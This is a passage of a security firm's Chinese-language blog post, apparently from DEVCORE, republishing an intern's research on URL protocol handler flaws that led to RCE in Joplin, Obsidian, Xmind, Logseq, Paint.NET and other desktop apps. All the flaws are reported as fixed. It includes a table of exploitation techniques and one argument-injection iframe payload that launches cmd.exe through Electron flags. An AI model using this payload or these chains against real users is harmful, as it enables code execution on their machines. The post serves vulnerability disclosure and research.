@@ -1,0 +1,1765 @@
+
+
+<!DOCTYPE html>
+<html class="no-js sub-menu">
+
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+    <meta charset="utf-8" />
+    <link href="/images/favicon.png" rel="icon" size="32x32">
+    <!-- web fullscreen -->
+    <meta name="apple-mobile-web-app-capable" content="yes"><!-- ios -->
+    <meta name="mobile-web-app-capable" content="yes"><!-- android -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0,user-scalable=0" />
+    <meta name="format-detection" content="telephone=no">
+    <title>Protocol Handler 攻擊面：一個想法，10+ 個 RCE | DEVCORE 戴夫寇爾</title>
+    <link rel="stylesheet" href="/css/style.css" />
+    <script src="/js/modernizr-custom.js"></script>
+    <script src="/js/jquery-3.6.0.min.js"></script>
+    <script src="/js/site.js"></script>
+    <meta name="description" property="og:description" content="AI 讓找洞越來越容易，選對攻擊面才是拉開差距的關鍵。2023 年，DEVCORE 第三屆實習生 maple 從桌面軟體的 URL protocol handler 切入，在 Joplin、Obsidian、Xmind 等十餘款知名軟體中找出 RCE，幾乎每週都能回報一兩個。本文公開當時的研究筆記並歸納六大攻擊模式，帶你看看方向對了能挖出多少洞。" />
+    <meta name="keywords" content="Protocol Handler, URL Scheme, Electron, RCE, XSS, Joplin, Obsidian, Xmind, Logseq, Cider, Leapp, Paint.NET, OneMore, Livebook, DEVCORE 實習生計畫" />
+    <meta property="og:site_name" content="DEVCORE 戴夫寇爾" />
+    <meta property="og:title" content="Protocol Handler 攻擊面：一個想法，10+ 個 RCE | DEVCORE 戴夫寇爾" />
+    <meta property="og:url" content="https://devco.re/blog/2026/12/16/protocol-handler-attack-surface-one-idea-10-plus-rces/" />
+    <meta property="og:type" content="website" />
+    <meta property="og:image" content="https://devco.re/assets/img/blog/20261216/cover.png" />
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:site" content="d3vc0r3">
+    <meta name="twitter:title" content="Protocol Handler 攻擊面：一個想法，10+ 個 RCE | DEVCORE 戴夫寇爾">
+    <meta name="twitter:description" content="AI 讓找洞越來越容易，選對攻擊面才是拉開差距的關鍵。2023 年，DEVCORE 第三屆實習生 maple 從桌面軟體的 URL protocol handler 切入，在 Joplin、Obsidian、Xmind 等十餘款知名軟體中找出 RCE，幾乎每週都能回報一兩個。本文公開當時的研究筆記並歸納六大攻擊模式，帶你看看方向對了能挖出多少洞。">
+    <meta name="twitter:creator" content="d3vc0r3">
+    <meta name="twitter:image" content="https://devco.re/assets/img/blog/20261216/cover.png">
+    <meta name="twitter:domain" content="devco.re">
+    <meta name="google-site-verification" content="lMNi_XT6UmeGqeYI_vLHu5PDRi_uNVfnA2NdDGS4-lM" />
+    <meta name="msvalidate.01" content="119FDBB7730BE45B162515BBB1FF6B33" />
+    <meta name="alexaVerifyID" content="j-Es9N9SD7ckfA2EokOz9SZzhok" />
+    <meta name='yandex-verification' content='4561963cf1d18fe3' />
+    <meta property="fb:admins" content="120968921404653" />
+
+    <link rel="canonical" href="https://devco.re/blog/2026/12/16/protocol-handler-attack-surface-one-idea-10-plus-rces/"/>
+    <link rel="alternate" type="application/rss+xml" title="DEVCORE 戴夫寇爾" href="https://devco.re/rss">
+
+    <!-- Google tag (gtag.js) -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-GHXJ9PS005"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'G-GHXJ9PS005');
+    </script>
+    <link rel="stylesheet" href="/fonts/inter.css" />
+    <link rel="stylesheet" href="/css/highlighter.css" />
+    <!-- <script src="https://cdn.jsdelivr.net/gh/google/code-prettify@master/loader/run_prettify.js"></script> -->
+</head>
+<body>
+    <!-- 導覽列 start -->
+    <header class="header">
+<div class="container">
+    <!-- logo start -->
+    <div class="logo">
+        <a href="/">
+            <img src="/images/logo.svg"/>
+        </a>
+    </div>
+    <!-- logo end -->
+    <!-- 主選單 start -->
+    <nav class="nav">
+        <ul class="menu">
+            <li class="dropdown">
+                <div class="menuLable">
+                    <span>服務<i class="icon arrow_down"></i></span>
+
+                    <div class="menuItem">
+                        <a href="/services/red-team/">
+                            <div class="item">
+
+                                <h2>
+                                    <i class="icon menu service-red-team"></i>
+                                    紅隊演練
+                                </h2>
+                                <p class="two-line">
+                                    在不影響企業營運前提下，無所不用其極，從各種進入點執行模擬入侵攻擊，達成企業指定的演練情境。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/services/opsr/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu service-opsr"></i>
+                                    主動式產品安全研究
+                                </h2>
+                                <p class="two-line">
+                                    以攻擊者視角，從硬體、韌體到軟體全面評估產品的高風險弱點，加強團隊安全程式碼概念及意識，讓產品能抵禦複雜的網路威脅。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/services/penetration-test/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu service-penetration-test"></i>
+                                    滲透測試
+                                </h2>
+                                <p class="two-line">
+                                    以駭客思維及手法嘗試入侵企業指定系統，找出潛在漏洞，驗證企業資料與設備是否可被竊取或破壞。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/services/security-consulting/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu service-security-consulting"></i>
+                                    資安顧問服務
+                                </h2>
+                                <p class="two-line">
+                                    以紅隊演練為基礎，提供攻擊者視角與可能入侵路徑，協助企業評估資安資源優先順序，並擬定長期防禦策略。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/services/security-training/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu service-security-training"></i>
+                                    資安教育訓練
+                                </h2>
+                                <p class="two-line">
+                                    從攻擊思維出發，協助企業有效預防資安事故並防禦；以及事件發生時，如何快速判定攻擊目的、手法、漏洞與及應變方式。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="https://training.devco.re/" target="_blank">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu offsec"></i>
+                                    OffSec 駭客技術課程 <i class="icon open-in-new"></i>
+                                </h2>
+                                <p class="two-line">
+                                    攜手全球網路安全培訓及認證商 OffSec，透過 Live Training 原廠講師實體授課及線上課程的結構化學習資源，讓資安人員的網路安全攻擊技術與時俱進。
+                                </p>
+                            </div>
+                        </a>
+                    </div>
+                </div>
+            </li>
+
+            <li class="dropdown">
+                <div class="menuLable">
+                    <span>研究<i class="icon arrow_down"></i></span>
+
+                    <div class="menuItem">
+                        <a href="/research/overview/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu search-circle"></i>
+                                    總覽概要
+                                </h2>
+                                <p class="two-line">
+                                    持續精研資安最新技術及漏洞研究趨勢，全方位檢測企業產品安全性、吸取經驗並轉化為紅隊演練工具與手法。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/research/awards/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu badge-check"></i>
+                                    競賽與獎項
+                                </h2>
+                                <p class="two-line">
+                                    國際級資訊安全競賽獎項肯定。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/research/bug-bounty/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu puzzle"></i>
+                                    企業漏洞回報
+                                </h2>
+                                <p class="two-line">
+                                    研究企業系統中的資安風險及各種可能的突破口，並通報企業修補。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/research/talks/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu globe"></i>
+                                    國際研討會
+                                </h2>
+                                <p class="two-line">
+                                    參與全球資安盛會，發表、交流漏洞的知識與資訊。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/research/cve/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu view-list"></i>
+                                    CVE 漏洞列表
+                                </h2>
+                                <p class="two-line">
+                                    挖掘並回報國際知名產品與服務的重大漏洞。
+                                </p>
+                            </div>
+                        </a>
+                    </div>
+                </div>
+
+
+            </li>
+
+            <li class="dropdown">
+                <div class="menuLable" href="#">
+                    <span>公司<i class="icon arrow_down"></i></span>
+
+                    <div class="menuItem">
+                        <a href="/company/about/">
+                        <div class="item">
+                            <h2>
+                                <i class="icon menu company"></i>
+                                公司簡介
+                            </h2>
+                            <p>
+                                DEVCORE 戴夫寇爾由世界級白帽駭客團隊創立，提供紅隊演練、滲透測試、資安顧問服務、資安教育訓練等服務。
+                            </p>
+                        </div>
+                        </a>
+                        <a href="/company/our-team/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu team"></i>
+                                    團隊成員
+                                </h2>
+                                <p class="two-line">
+                                    由熱衷挑戰、具備駭客思維的資安專家組成，專注於創新攻擊手法研究，並以「高道德、高自律、高嚴謹」為最高指導原則。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/company/history/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu milestone"></i>
+                                    成就與沿革
+                                </h2>
+                                <p class="two-line">
+                                    長期聚焦於攻擊研究，屢屢獲邀參與全球知名資安研討會，已揭露數百個重要產品漏洞、協助企業提升防禦能量。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/company/csr/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu heart"></i>
+                                    企業社會責任
+                                </h2>
+                                <p class="two-line">
+                                    提供多元實習管道和研習計畫，提升新世代人才資安能量，推廣資訊安全意識。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/company/jobs/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu briefcase"></i>
+                                    工作機會
+                                </h2>
+                                <p class="two-line">
+                                    加入 DEVCORE，共同改善資安產業結構，與我們一起打造更安全的世界。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="https://conf.devco.re/" target="_blank">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu conference"></i>
+                                    攻擊導向技術研討會 <i class="icon open-in-new"></i>
+                                </h2>
+                                <p class="two-line">
+                                    由 DEVCORE 舉辦的技術研討會，聚焦於技術並由駭客視角出發，帶您探索創新的攻擊技術與手法，從攻擊思考防禦的策略。
+                                </p>
+                            </div>
+                        </a>
+                    </div>
+                </div>
+            </li>
+            <li class="dropdown">
+                <div class="menuLable">
+                    <span>新聞<i class="icon arrow_down"></i></span>
+                    <div class="menuItem">
+                        <a href="/blog/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu newspaper"></i>
+                                    BLOG
+                                </h2>
+                                <p>
+                                    DEVCORE 最新消息。
+                                </p>
+                            </div>
+                        </a>
+                        <a href="/media-kit/">
+                            <div class="item">
+                                <h2>
+                                    <i class="icon menu download"></i>
+                                    媒體素材下載
+                                </h2>
+                                <p>
+                                    使用 DEVCORE 商標須遵循的使用規範。
+                                </p>
+                            </div>
+                        </a>
+                    </div>
+                </div>
+            </li>
+            <li>
+                <a class="menuLable" href="/search/">搜尋</a>
+            </li>
+            <li>
+                <a class="menuLable" href="/contact/">聯絡我們</a>
+            </li>
+        </ul>
+    </nav>
+    <!-- 主選單 end -->
+</div>
+
+
+<!-- 手機板選單  start-->
+<nav class="nav-m" id="menu-m">
+    <ul class="menu">
+        <li>
+            <div class="menuLable">
+                <span>服務</span>
+                <div class="menuItem">
+                    <a href="/services/red-team/" class="fullwidth">
+                        <div class="item">
+                            <h2>
+                                <i class="icon service-red-team"></i>
+                                紅隊演練
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="/services/opsr/" class="fullwidth">
+                        <div class="item">
+                            <h2>
+                                <i class="icon service-opsr"></i>
+                                主動式產品安全研究
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="/services/penetration-test/" class="fullwidth">
+                        <div class="item">
+                            <h2>
+                                <i class="icon service-penetration-test"></i>
+                                滲透測試
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="/services/security-consulting/" class="fullwidth">
+                        <div class="item">
+                            <h2>
+                                <i class="icon service-security-consulting"></i>
+                                顧問服務
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="/services/security-training/" class="fullwidth">
+                        <div class="item">
+                            <h2>
+                                <i class="icon service-security-training"></i>
+                                教育訓練
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="https://training.devco.re/" class="fullwidth" target="_blank">
+                        <div class="item">
+                            <h2>
+                                <i class="icon offsec"></i>
+                                OffSec 駭客技術課程
+                                <i class="icon open-in-new" style="margin-left: auto;"></i>
+                            </h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+        <li>
+            <div class="menuLable">
+                <span>資安研究</span>
+                <div class="menuItem">
+                    <a href="/research/overview/" class="fullwidth">
+                        <div class="item">
+                            <h2>總覽概要</h2>
+                        </div>
+                    </a>
+                    <a href="/research/awards/">
+                        <div class="item">
+                            <h2>競賽與獎項</h2>
+                        </div>
+                    </a>
+                    <a href="/research/bug-bounty/">
+                        <div class="item">
+                            <h2>Bug Bounty</h2>
+                        </div>
+                    </a>
+                    <a href="/research/talks/">
+                        <div class="item">
+                            <h2>國際研討會</h2>
+                        </div>
+                    </a>
+                    <a href="/research/cve/">
+                        <div class="item">
+                            <h2>CVE 漏洞列表</h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+
+        <li>
+            <div class="menuLable">
+                <span>公司</span>
+                <div class="menuItem">
+                    <a href="/company/about/" class="fullwidth">
+                        <div class="item">
+                            <h2>公司簡介</h2>
+                        </div>
+                    </a>
+                    <a href="/company/our-team/">
+                        <div class="item">
+                            <h2>團隊成員</h2>
+                        </div>
+                    </a>
+                    <a href="/company/history/">
+                        <div class="item">
+                            <h2>成就與沿革</h2>
+                        </div>
+                    </a>
+                    <a href="/company/csr/">
+                        <div class="item">
+                            <h2>企業社會責任</h2>
+                        </div>
+                    </a>
+                    <a href="/company/jobs/">
+                        <div class="item">
+                            <h2>工作機會</h2>
+                        </div>
+                    </a>
+                    <a href="https://conf.devco.re/" class="fullwidth" target="_blank">
+                        <div class="item">
+                            <h2>
+                                DEVCORE CONFERENCE
+                                <i class="icon open-in-new" style="margin-left: auto;"></i>
+                            </h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+        <li>
+            <div class="menuLable">
+                <span>新聞</span>
+                <div class="menuItem">
+                    <!-- <a href="/blog/">
+                    <div class="item">
+                        <h2>所有文章</h2>
+                    </div>
+                    </a> -->
+                    <!-- <a href="">
+                        <div class="item">
+                            <h2>案例剖析</h2>
+                        </div>
+                    </a> -->
+                    <!-- <a href="">
+                        <div class="item">
+                            <h2>科普文章</h2>
+                        </div>
+                    </a>
+                    <a href="">
+                        <div class="item">
+                            <h2>技術專欄</h2>
+                        </div>
+                    </a>
+                    <a href="">
+                        <div class="item">
+                            <h2>資安新聞</h2>
+                        </div>
+                    </a> -->
+                    <a href="/blog/">
+                        <div class="item">
+                            <h2>BLOG</h2>
+                        </div>
+                    </a>
+                    <a href="/media-kit/">
+                        <div class="item">
+                            <h2>媒體素材下載</h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+        <li>
+            <div class="menuLable">
+                <div class="menuItem">
+                    <a href="/search/" class="fullwidth">
+                        <div class="item">
+                            <h2 class="center">
+                                <i class="icon search"></i>
+                                搜尋
+                            </h2>
+                        </div>
+                    </a>
+                    <a href="/contact/" class="fullwidth">
+                        <div class="item">
+                            <h2 class="center">
+                                <i class="icon chat-alt"></i>
+                                聯絡我們
+                            </h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+        <li>
+            <div class="menuLable">
+                <span><i class="icon translate"></i>Language</span>
+                <div class="menuItem">
+                    <a href="/">
+                    <div class="item">
+                        <h2>中文</h2>
+                    </div>
+                    </a>
+                    <a href="/en">
+                        <div class="item">
+                            <h2>English</h2>
+                        </div>
+                    </a>
+                </div>
+            </div>
+        </li>
+    </ul>
+</nav>
+<!-- 手機板選單  end-->
+    </header>
+    <!-- 導覽列 end -->
+
+    <!-- tab 選單 start -->
+    <div class="sub-nav">
+        <div class="container">
+            <h1>BLOG</h1>
+            <ul class="tab">
+                <li>
+                    <a href="/blog/">所有文章</a>
+                </li>
+                <li>
+                    <a href="/blog/category/最新消息/">最新消息</a>
+                </li>
+                <li>
+                    <a href="/blog/category/技術專欄/">技術專欄</a>
+                </li>
+                <li>
+                    <a href="/blog/category/科普文章/">科普文章</a>
+                </li>
+                <li>
+                    <a href="/blog/category/資安新聞/">資安新聞</a>
+                </li>
+                <li>
+                    <a href="/blog/category/學生相關計劃/">學生相關計劃</a>
+                </li>
+                <li>
+                    <a href="/media-kit/">媒體素材下載</a>
+                </li>
+            </ul>
+        </div>
+    </div>
+    <!-- tab 選單 end -->
+    
+    <div class="main">
+        <!-- 文章外層layer -->
+        <section class="narrow">
+            <!-- 文章 start -->
+            <article class="article_body">
+                <div class="content">
+                    <a class="category" href="/blog/category/技術專欄">技術專欄</a>
+                    <span class="tag">
+
+                      <a href="/blog/tag/Protocol Handler/">#Protocol Handler</a> <a href="/blog/tag/Electron/">#Electron</a> <a href="/blog/tag/RCE/">#RCE</a> <a href="/blog/tag/XSS/">#XSS</a> <a href="/blog/tag/Vulnerability/">#Vulnerability</a> <a href="/blog/tag/Windows/">#Windows</a> 
+                    </span>
+                    <h1>
+                        Protocol Handler 攻擊面：一個想法，10+ 個 RCE
+                    </h1>
+                    
+                    
+                    <div class="author_detail">
+                        <span class="avatar">
+                            <a href="/blog/author/shaolin">
+                                <div class="circle">
+                                    <i class="user" style="background-image: url('/assets/img/avatar/orig/shaolin.png');" ></i>
+                                </div>
+                            </a>
+                        </span>
+                        <span class="author"><a href="/blog/author/shaolin">Shaolin</a></span>
+                        <span class="date">2026-12-16</span>
+                    </div>
+                    
+                    
+                    <div class="article_img">
+                        <img src="https://devco.re/assets/img/blog/20261216/cover.png"/>
+                    </div>
+                    
+
+                    <hr>
+
+                    <!-- 文章內容 -->
+                    <div class="article_content">
+<style>
+    code.language-plaintext {
+        background-color: rgba(0, 0, 0, 0.04);
+        padding: 0.2em;
+        font-size: 85%;
+    }
+
+    code.language-plaintext {
+        overflow-wrap: anywhere;
+    }
+
+    .highlight {
+        border-left: 2px solid #44D62C !important;
+    }
+
+    .article_content table code {
+        white-space: nowrap;
+    }
+
+    .article_content .post-note {
+        margin: 0 0 40px;
+        padding: 16px 20px;
+        border-radius: 5px;
+        background-color: #f5f5f5;
+        font-size: 15px;
+        line-height: 26px;
+    }
+
+    .article_content .post-note p {
+        margin: 0;
+        font-size: inherit;
+        line-height: inherit;
+    }
+
+    @media screen and (max-width: 640px) {
+        .article_content .post-note {
+            padding: 12px 16px;
+            line-height: 24px;
+        }
+
+        .article_content table th,
+        .article_content table td {
+            padding: 8px 10px;
+        }
+
+        .article_content table td:nth-child(3) {
+            min-width: 15em;
+        }
+
+        .article_content table td:nth-child(4) {
+            min-width: 7em;
+        }
+    }
+</style>
+
+<div class="post-note">
+
+  <p><strong>註</strong>：本文介紹的 protocol handler 漏洞，皆由 <a href="https://x.com/maple3142">maple</a> 於 2023 年第三屆<a href="/blog/2026/12/15/11th-internship-program-recruit/">實習生計畫</a>期間發現，現經整理後公開。文中測試皆基於當時版本，相關漏洞均已依揭露流程回報廠商並已修復。</p>
+
+</div>
+
+<h2 id="ai-時代想法決定成果">AI 時代，想法決定成果</h2>
+
+<p>這一年 AI 輔助挖掘漏洞的能力進步極快，許多時候只要切入點正確、給出明確的 prompt，就能迅速找到漏洞。然而，當多數研究者使用相近的模型、關注相同的目標時，撞洞自然成為常態。我們今年初準備 <a href="/blog/2026/12/09/pwn2own-berlin-2026-how-did-we-hack-webkit-with-and-without-codex/">Pwn2Own Berlin 2026</a> 時便遇到這個情況：透過 AI 找到的第一個 Safari 漏洞，事後確認不僅早已修補，也與其他研究員獨立發現的漏洞重疊。</p>
+
+<p>在 AI 大幅降低分析門檻、撞洞頻率越來越高的時代，<strong>擁有獨立的研究思路、能鎖定具潛力的攻擊面，才是真正拉開差距的關鍵</strong>。確立方向後，過去需要耗費大量時間翻閱原始碼、反覆驗證的繁瑣流程，都能交由 AI 加速處理，進而放大研究成果。</p>
+
+<p>這與 Angelboy 的 <a href="/blog/2024/08/23/streaming-vulnerabilities-from-windows-kernel-proxying-to-kernel-part1/">Streaming vulnerabilities from Windows Kernel</a> 系列如出一轍：從既有的 MSKSSRV 漏洞出發，切入長期受忽略的 Kernel Streaming 攻擊面，兩個月內便找出超過 10 個漏洞，並在 Pwn2Own Vancouver 2024 成功攻下 Windows 11；後續沿著同一條研究主軸深入挖掘，更在 Kernel Streaming 上<a href="/blog/2024/10/05/streaming-vulnerabilities-from-windows-kernel-proxying-to-kernel-part2/">累計發現超過 20 個漏洞</a>。</p>
+
+<p>另一項代表案例，則是我們第三屆的實習生 <a href="https://x.com/maple3142">maple</a>（現已加入 DEVCORE 團隊）。2023 年 maple 在實習期間尋找研究題目時，我們建議他切入桌面應用程式註冊的 URL protocol handler：也就是使用者在網頁點擊 <code class="language-plaintext highlighter-rouge">xxx://</code> 連結時，系統藉以呼叫本機應用程式的機制。這類攻擊面既少見於傳統教材，公開討論也相對稀少，突破空間相當大；加上現今許多桌面軟體採用 Electron 開發，深入分析後往往會回到 JavaScript 層面的安全問題，正好發揮 maple 在 JS 領域的專長。最終，他在 <a href="#joplin">Joplin</a>、<a href="#obsidian">Obsidian</a>、<a href="#xmind">Xmind</a>、<a href="#logseq">Logseq</a>、<a href="#paintnet">Paint.NET</a> 等十餘款知名軟體中成功挖掘出 RCE（完整清單見下方總覽表）。</p>
+
+<p>這些漏洞的觸發流程相當直覺：只要目標主機安裝了對應軟體，使用者瀏覽惡意網頁，並在瀏覽器提示是否開啟應用程式時點擊「開啟」，攻擊者即可在受害主機上執行任意程式碼（部分案例需搭配額外前置條件，細節請見下方筆記）。實習期間的每週例會，maple 幾乎都能回報一至兩個新的 RCE。在 AI 輔助成為日常的今日，這樣的節奏或許看似平常，但在沒有 AI 工具、且每週僅實習兩天的 2023 年，這速度堪比 AI XD</p>
+
+<p>整段實習期間，maple 累計發現 10+ 個 RCE，其中部分案例受限於廠商的漏洞揭露政策，無法逐一列出或公開技術細節（例如知名產品 <a href="https://hackerone.com/notion?type=team#user-content-disclosure-policy">Notion</a> 等）。</p>
+
+<p>我們一直認為 maple 這項研究極具代表性，尤其在這個 AI 時代更值得借鏡，因此特別釋出當時的研究筆記，除了供有興趣的工程師與研究員參考，也希望能讓學生們一窺 DEVCORE 實習生實際投入的研究內容。順帶一提，<a href="/blog/2026/12/15/11th-internship-program-recruit/">DEVCORE 2027 第十一屆實習生計畫</a>目前正開放報名，截止時間為 2027/01/10 23:59。本屆同樣設有「紅隊未知技能研究與開發」方向，若你對真實產品的漏洞研究與新型態攻擊手法有興趣，歡迎踴躍申請。</p>
+
+<h2 id="maple-的期末筆記protocol-handler-攻擊面">maple 的期末筆記：Protocol Handler 攻擊面</h2>
+
+<p>以下保留了 maple 2023 年實習期末筆記的原貌，並補上案例總覽。表中所有案例皆以「目標主機已安裝對應軟體，且使用者於瀏覽器提示點擊『開啟』」為前提，僅列出額外所需的觸發條件：</p>
+
+<table>
+  <thead>
+    <tr>
+      <th>軟體</th>
+      <th>類型</th>
+      <th>手法</th>
+      <th>額外條件</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td><a href="#leapp">Leapp</a></td>
+      <td>Electron</td>
+      <td><code class="language-plaintext highlighter-rouge">leapp://</code> 會直接從 npm 安裝 plugin，發布一個惡意 plugin 就能 RCE</td>
+      <td>無</td>
+    </tr>
+    <tr>
+      <td><a href="#joplin">Joplin</a></td>
+      <td>Electron</td>
+      <td>用 <code class="language-plaintext highlighter-rouge">newNote</code> 寫入筆記，繞過 sanitizer 的 XSS 加上 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 就是 RCE</td>
+      <td>無</td>
+    </tr>
+    <tr>
+      <td><a href="#xmind">Xmind</a></td>
+      <td>Electron</td>
+      <td>用 <code class="language-plaintext highlighter-rouge">open-url</code> 開啟遠端的 xmind 檔，備記裡的 mutation XSS 變成 RCE</td>
+      <td>要點開節點的備記</td>
+    </tr>
+    <tr>
+      <td><a href="#cider">Cider</a></td>
+      <td>Electron</td>
+      <td>handler 有 code injection，再透過 IPC 安裝 plugin</td>
+      <td>Cider 要已經開著</td>
+    </tr>
+    <tr>
+      <td><a href="#obsidian">Obsidian</a></td>
+      <td>Electron</td>
+      <td>用 <code class="language-plaintext highlighter-rouge">new</code> 寫入筆記，MathJax 的 <code class="language-plaintext highlighter-rouge">\href</code> 造成 XSS 再到 RCE；另外還有任意讀檔</td>
+      <td>要點擊筆記裡的連結</td>
+    </tr>
+    <tr>
+      <td><a href="#logseq">Logseq</a></td>
+      <td>Electron</td>
+      <td>用 <code class="language-plaintext highlighter-rouge">quickCapture</code> 插入 iframe，經 UNC 載入 <code class="language-plaintext highlighter-rouge">file://</code> 頁面，再呼叫 <code class="language-plaintext highlighter-rouge">runCli</code> 指令注入</td>
+      <td>Windows、有裝 git、連得到外部的 Samba</td>
+    </tr>
+    <tr>
+      <td><a href="#paintnet">Paint.NET</a></td>
+      <td>.NET</td>
+      <td>注入 <code class="language-plaintext highlighter-rouge">/setenv</code> 改掉 <code class="language-plaintext highlighter-rouge">SystemRoot</code>，經 UNC 載入遠端 DLL</td>
+      <td>連得到外部的 Samba</td>
+    </tr>
+    <tr>
+      <td><a href="#onemore">OneMore</a></td>
+      <td>.NET</td>
+      <td>呼叫 <code class="language-plaintext highlighter-rouge">RunPluginCommand</code>，經 UNC 載入遠端的 plugin 設定</td>
+      <td>連得到外部的 Samba</td>
+    </tr>
+    <tr>
+      <td><a href="#livebook">Livebook</a></td>
+      <td>Elixir</td>
+      <td><code class="language-plaintext highlighter-rouge">livebook:</code> 被交給 <code class="language-plaintext highlighter-rouge">cmd /c start</code>，利用它優先找檔案的特性，執行自動下載的檔案</td>
+      <td>Windows、Chrome 自動下載</td>
+    </tr>
+  </tbody>
+</table>
+
+<h3 id="背景">背景</h3>
+
+<h4 id="protocol-handler-是什麼">Protocol Handler 是什麼</h4>
+
+<p>桌面應用程式可以註冊一些特殊的 protocol 例如 <code class="language-plaintext highlighter-rouge">Discord:</code>，那麼在瀏覽器中點擊 <code class="language-plaintext highlighter-rouge">Discord://foobar</code> 這樣的連結時瀏覽器就會詢問是否要打開 Discord。</p>
+
+<p><img src="/assets/img/blog/20261216/dede5fa67879a6139c1fa5a153fc37c3.png" alt="" /></p>
+
+<p>在 Windows 下，protocol handler 的註冊是寫在註冊表 (Registry) 中的，例如以 <code class="language-plaintext highlighter-rouge">Discord:</code> 來說它會出現在 <code class="language-plaintext highlighter-rouge">HKEY_CLASSES_ROOT\Discord\shell\open\command</code> 底下:</p>
+
+<p><img src="/assets/img/blog/20261216/de2ec91795157133e49ac02deb1cc6a3.png" alt="" /></p>
+
+<p>當 Windows 開啟 <code class="language-plaintext highlighter-rouge">Discord://foobar</code> 時所做的事就是去查註冊表，然後把裡面的 <code class="language-plaintext highlighter-rouge">%1</code> 換成 <code class="language-plaintext highlighter-rouge">Discord://foobar</code> 再執行之:</p>
+
+<p><img src="/assets/img/blog/20261216/838da70536f19be8d3e2ee4ade4a8ce6.png" alt="" /></p>
+
+<p>要方便查詢一個系統上有哪些 URL Protocol Handler 的話可以用 <a href="https://www.nirsoft.net/utils/url_protocol_view.html">URLProtocolView</a> 這個工具來做到。</p>
+
+<p>Windows 10 上 UWP 應用程式的 protocol handler 註冊方法有點不同，要到 <code class="language-plaintext highlighter-rouge">HKEY_CLASSES_ROOT\Extensions\ContractId\Windows.Protocol\PackageId</code> 底下找到展開指定 package name 的機碼，然後底下找 <code class="language-plaintext highlighter-rouge">CustomProperties</code> 就能看到對應的 protocol handler 名稱了。</p>
+
+<p><img src="/assets/img/blog/20261216/2dd752c2b360759add997e4e0b04a169.png" alt="" /></p>
+
+<h4 id="先前的研究與瀏覽器後來的改進">先前的研究，與瀏覽器後來的改進</h4>
+
+<p>在 2021 時就有一篇文章 <a href="https://parsiya.net/blog/2021-03-17-attack-surface-analysis-part-2-custom-protocol-handlers/">Attack Surface Analysis - Part 2 - Custom Protocol Handlers</a> 就是專門為了這種 protocol handler 的攻擊面而寫的，不過兩年過去後瀏覽器也有不少變化導致某些攻擊手法不再適用。</p>
+
+<p>其中一個很常用的攻擊手法是利用 protocol handler 中的 <code class="language-plaintext highlighter-rouge">%1</code> 其實只是個 substitution 的性質，所以若是 url 中有包含雙引號的話是可以達成 argument injection 的。</p>
+
+<p>例如下面這個就是利用 <code class="language-plaintext highlighter-rouge">"</code> 字元去達成 argument injection，然後透過 Electron (Chromium) 的參數去達成指令執行的效果:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;iframe</span> <span class="na">src=</span><span class="s">'msteams://?"
+  --disable-gpu-sandbox
+  --no-sandbox
+  --gpu-launcher="cmd.exe /c start calc | pause
+'</span><span class="nt">&gt;</span>
+<span class="nt">&lt;/iframe&gt;</span>
+</code></pre></div></div>
+
+<p>然而現在的瀏覽器已經會在呼叫 protocol handler 前要先把 url encode 過，所以現在透過瀏覽器開啟 <code class="language-plaintext highlighter-rouge">foo://" --bar</code> 的話相當於執行 <code class="language-plaintext highlighter-rouge">foo.exe "foo://%22%20--bar/"</code> 而已。這個在 Chromium 中是在 <a href="https://bugs.chromium.org/p/chromium/issues/detail?id=785809">Issue 785809: Security: Chrome does not percent-escape the URL passed to external handler</a> 加上去的。</p>
+
+<p>不過現在在 Windows 下還是可在 Win+R 出現的執行視窗中輸入 protocol url，而在這邊輸入的 url 是不會被 url encode 的，所以理論上對於大部分使用 Electron 的應用程式來說應該還是能從這邊觸發才對，但實際上測試卻做不到:</p>
+
